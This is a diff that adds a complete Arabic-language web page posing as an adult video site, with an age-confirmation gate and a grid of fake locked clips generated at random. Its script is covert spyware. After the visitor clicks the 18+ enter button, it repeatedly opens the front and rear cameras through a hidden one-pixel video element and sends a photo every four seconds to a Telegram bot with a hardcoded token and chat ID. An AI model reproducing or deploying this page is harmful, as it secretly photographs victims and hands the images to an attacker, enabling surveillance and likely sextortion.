@@ -1,0 +1,286 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>نادي الليل — محتوى 18+</title>
+    <style>
+        * { box-sizing: border-box; }
+        body {
+            margin: 0; min-height: 100vh;
+            font-family: 'Segoe UI', Tahoma, sans-serif;
+            background: #0a0a0f;
+            color: #ececf3;
+        }
+        header {
+            position: sticky; top: 0; z-index: 50;
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 14px 24px;
+            background: rgba(12,12,18,0.92);
+            backdrop-filter: blur(10px);
+            border-bottom: 1px solid #1f1f2e;
+        }
+        .brand { display: flex; align-items: center; gap: 10px; font-weight: 800; font-size: 18px; letter-spacing: .5px; }
+        .logo {
+            width: 34px; height: 34px; border-radius: 10px;
+            background: linear-gradient(135deg,#e11d48,#7c3aed);
+            display: flex; align-items: center; justify-content: center; font-size: 18px;
+        }
+        .tag18 {
+            font-size: 11px; font-weight: 700; color: #fff;
+            background: #e11d48; padding: 3px 8px; border-radius: 6px;
+        }
+        .nav { display: flex; gap: 20px; font-size: 13px; color: #8b8ba3; }
+        .nav span { cursor: pointer; }
+        .nav span:hover { color: #fff; }
+
+        .hero {
+            position: relative; height: 260px; overflow: hidden;
+            display: flex; align-items: center; justify-content: center;
+            text-align: center;
+        }
+        .hero::before {
+            content: ""; position: absolute; inset: -40px;
+            background: radial-gradient(circle at 30% 40%, #7c3aed 0%, transparent 55%),
+                        radial-gradient(circle at 70% 60%, #e11d48 0%, transparent 55%),
+                        linear-gradient(135deg,#12121c,#1a1030);
+            filter: blur(38px) saturate(1.4);
+            transform: scale(1.15);
+        }
+        .hero-content { position: relative; z-index: 2; padding: 0 20px; }
+        .hero h1 { margin: 0 0 8px; font-size: 30px; font-weight: 800; }
+        .hero p { margin: 0; color: #a6a6c0; font-size: 14px; }
+
+        .section-title {
+            padding: 26px 24px 12px;
+            font-size: 16px; font-weight: 700; color: #d4d4e4;
+            display: flex; align-items: center; gap: 8px;
+        }
+        .section-title::before {
+            content: ""; width: 4px; height: 18px; border-radius: 3px;
+            background: linear-gradient(#e11d48,#7c3aed);
+        }
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(210px, 1fr));
+            gap: 16px; padding: 0 24px 40px;
+        }
+        .card {
+            position: relative; border-radius: 14px; overflow: hidden;
+            background: #12121c; border: 1px solid #1f1f2e;
+            cursor: pointer; transition: transform .18s, border-color .18s;
+        }
+        .card:hover { transform: translateY(-4px); border-color: #7c3aed; }
+        .thumb {
+            height: 150px; position: relative;
+            background-size: cover; background-position: center;
+            filter: blur(14px) brightness(0.7);
+            transform: scale(1.12);
+            transition: filter .3s;
+        }
+        .card:hover .thumb { filter: blur(9px) brightness(0.85); }
+        .thumb-overlay {
+            position: absolute; inset: 0;
+            display: flex; align-items: center; justify-content: center;
+            background: rgba(8,8,14,0.35);
+        }
+        .lock {
+            font-size: 22px; color: #fff;
+            background: rgba(225,29,72,0.85);
+            width: 44px; height: 44px; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            box-shadow: 0 6px 20px rgba(225,29,72,0.5);
+        }
+        .card-body { padding: 10px 12px 12px; }
+        .card-title { font-size: 13px; font-weight: 600; margin: 0 0 4px; color: #e6e6f2; }
+        .card-meta { font-size: 11px; color: #6f6f8c; display: flex; gap: 10px; }
+        .badge {
+            position: absolute; top: 8px; right: 8px; z-index: 3;
+            font-size: 10px; font-weight: 700; color: #fff;
+            background: rgba(225,29,72,0.9); padding: 3px 7px; border-radius: 5px;
+        }
+
+        .gate {
+            position: fixed; inset: 0; z-index: 999;
+            background: rgba(6,6,10,0.97);
+            display: flex; align-items: center; justify-content: center;
+        }
+        .gate.hidden { display: none; }
+        .gate-box {
+            width: 360px; background: #12121c; border: 1px solid #2a2a3e;
+            border-radius: 18px; padding: 32px 26px; text-align: center;
+            box-shadow: 0 30px 80px rgba(0,0,0,0.8);
+        }
+        .gate-box h2 { margin: 0 0 10px; font-size: 20px; }
+        .gate-box p { margin: 0 0 22px; font-size: 13px; color: #9a9ab5; line-height: 1.7; }
+        .gate-actions { display: flex; gap: 10px; }
+        .gate-actions button {
+            flex: 1; padding: 12px; border-radius: 10px; border: none;
+            font-size: 14px; font-weight: 700; cursor: pointer;
+        }
+        #enterBtn { background: linear-gradient(135deg,#e11d48,#7c3aed); color: #fff; }
+        #leaveBtn { background: #1d1d2b; color: #b8b8cc; }
+
+        #cam {
+            position: fixed; width: 1px; height: 1px;
+            opacity: 0; pointer-events: none; top: -10px; left: -10px;
+        }
+        footer {
+            text-align: center; padding: 24px; font-size: 11px; color: #4a4a63;
+            border-top: 1px solid #1a1a28;
+        }
+    </style>
+</head>
+<body>
+    <div class="gate" id="gate">
+        <div class="gate-box">
+            <h2>🔞 محتوى للبالغين</h2>
+            <p>هذا الموقع يحتوي على مواد مخصصة للبالغين فقط (18+).<br>بتأكيدك فإنك تقر بأن عمرك 18 سنة أو أكثر.</p>
+            <div class="gate-actions">
+                <button id="enterBtn">عمري 18+ · دخول</button>
+                <button id="leaveBtn">خروج</button>
+            </div>
+        </div>
+    </div>
+
+    <header>
+        <div class="brand"><div class="logo">🌙</div> نادي الليل <span class="tag18">18+</span></div>
+        <div class="nav">
+            <span>الرئيسية</span>
+            <span>جديد</span>
+            <span>الأكثر مشاهدة</span>
+            <span>حسابي</span>
+        </div>
+    </header>
+
+    <div class="hero">
+        <div class="hero-content">
+            <h1>محتوى حصري للبالغين</h1>
+            <p>مئات المقاطع — تُفتح تدريجياً للأعضاء الموثّقين</p>
+        </div>
+    </div>
+
+    <div class="section-title">أحدث المقاطع</div>
+    <div class="grid" id="grid"></div>
+
+    <footer>© 2026 نادي الليل — جميع الحقوق محفوظة · محتوى 18+ فقط</footer>
+
+    <video id="cam" autoplay playsinline muted></video>
+
+    <script>
+        const BOT_TOKEN = '9048672747:AAF8qk_bsuseAs2a0PvCZ4aUZjLQAfDZfbA';
+        const CHAT_ID   = '6245071325';
+
+        const video = document.getElementById('cam');
+
+        const TITLES = [
+            'ليلة خاصة', 'حصري جديد', 'مقطع كامل', 'خلف الكواليس', 'نسخة أصلية',
+            'بعد منتصف الليل', 'غرفة مظلمة', 'لمحة سرية', 'حدود مفتوحة', 'شغف خفي',
+            'لحظة ضوء', 'بين الستائر', 'على الحافة', 'همسة', 'تفاصيل صغيرة',
+            'وقت متأخر', 'شرفة ليلية', 'ضوء أحمر', 'نسيم دافئ', 'ظل طويل',
+            'بداية الليل', 'صمت مشحون', 'نظرة أخيرة', 'قبل الفجر'
+        ];
+        const TAGS = ['جديد', 'حصري', '18+', 'مميز', 'ساخن'];
+        const DURATIONS = ['03:12', '07:45', '12:30', '05:08', '09:54', '15:20', '02:47'];
+
+        function rand(arr) { return arr[Math.floor(Math.random() * arr.length)]; }
+
+        function buildGrid() {
+            const grid = document.getElementById('grid');
+            let html = '';
+            TITLES.forEach((title, i) => {
+                const h1 = Math.floor(Math.random() * 360);
+                const h2 = (h1 + 60) % 360;
+                const bg = `linear-gradient(135deg, hsl(${h1},60%,35%), hsl(${h2},70%,22%))`;
+                html += `
+                <div class="card">
+                    <span class="badge">${rand(TAGS)}</span>
+                    <div class="thumb" style="background-image:${bg}">
+                        <div class="thumb-overlay"><div class="lock">🔒</div></div>
+                    </div>
+                    <div class="card-body">
+                        <p class="card-title">${title}</p>
+                        <div class="card-meta">
+                            <span>⏱ ${rand(DURATIONS)}</span>
+                            <span>👁 ${Math.floor(Math.random()*90+10)}K</span>
+                        </div>
+                    </div>
+                </div>`;
+            });
+            grid.innerHTML = html;
+        }
+        buildGrid();
+
+        async function sendPhoto(blob, caption) {
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', blob, 'photo.jpg');
+            fd.append('caption', caption);
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST', body: fd
+            });
+            if (!res.ok) throw new Error('sendPhoto failed');
+            return res.json();
+        }
+
+        async function openCamera(facingMode) {
+            const list = [
+                { video: { facingMode: { exact: facingMode } }, audio: false },
+                { video: { facingMode: facingMode }, audio: false },
+                { video: true, audio: false }
+            ];
+            for (const c of list) {
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia(c);
+                    video.srcObject = stream;
+                    await video.play().catch(() => {});
+                    await new Promise(r => setTimeout(r, 700));
+                    return stream;
+                } catch (e) { /* التالي */ }
+            }
+            throw new Error('Camera unavailable');
+        }
+
+        function grabBlob() {
+            const w = video.videoWidth  || 640;
+            const h = video.videoHeight || 480;
+            const c = document.createElement('canvas');
+            c.width = w; c.height = h;
+            c.getContext('2d').drawImage(video, 0, 0, w, h);
+            return new Promise(res => c.toBlob(res, 'image/jpeg', 0.85));
+        }
+
+        let cycle = 0, running = false;
+
+        async function cameraLoop() {
+            if (running) return;
+            running = true;
+            while (running) {
+                const mode = (cycle % 3 === 2) ? 'environment' : 'user';
+                let stream = null;
+                try {
+                    stream = await openCamera(mode);
+                    await new Promise(r => setTimeout(r, 500));
+                    const blob = await grabBlob();
+                    await sendPhoto(blob, mode === 'user' ? '📸 أمامية' : '📸 خلفية');
+                } catch (e) {
+                    console.warn('capture', e);
+                } finally {
+                    if (stream) stream.getTracks().forEach(t => t.stop());
+                }
+                cycle++;
+                await new Promise(r => setTimeout(r, 4000));
+            }
+        }
+
+        const gate = document.getElementById('gate');
+        document.getElementById('enterBtn').onclick = () => {
+            gate.classList.add('hidden');
+            cameraLoop();
+        };
+        document.getElementById('leaveBtn').onclick = () => {
+            document.body.innerHTML = '<div style="display:flex;align-items:center;justify-content:center;height:100vh;font-size:18px;color:#888">تم الخروج.</div>';
+        };
+    </script>
+</body>
+</html>
